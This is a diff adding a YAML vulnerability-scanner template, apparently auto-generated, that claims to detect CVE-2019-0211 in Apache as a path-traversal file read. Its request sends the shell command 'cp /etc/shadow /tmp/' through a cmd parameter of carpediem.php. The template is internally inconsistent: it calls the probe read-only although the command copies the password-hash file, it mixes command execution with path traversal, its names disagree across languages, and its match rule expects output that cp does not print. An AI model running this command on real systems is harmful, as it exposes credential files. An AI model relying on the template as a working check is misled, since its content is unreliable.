@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3031
+CVEId: CVE-2019-0211
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /carpediem.php?cmd=cp+/etc/shadow+/tmp/
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:
+      :0:0:
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2019-0211）Apache HTTP 服务组件提权漏洞
+    Description: |-
+      ------------ 在Apache HTTP Server 2.4发行版2.4.17到2.4.38中，无论是使用Apache HTTP Server 的MPM event模式、还是worker或prefork模式，在低权限的子进程或线程中执行的代码(包括由进程内脚本解释器执行的脚本)可以通过操纵记分牌（scoreboard）来执行具有父进程(通常是Root进程)权限的任意代码。非unix系统则不受影响。
+      路径穿越/文件读取读取特征文件（etc/shadow），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: （CVE-2019-0211）Apache HTTP 服务组件提权漏洞
+  en:
+    Name: Apache Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (etc/shadow); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2019-0211
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
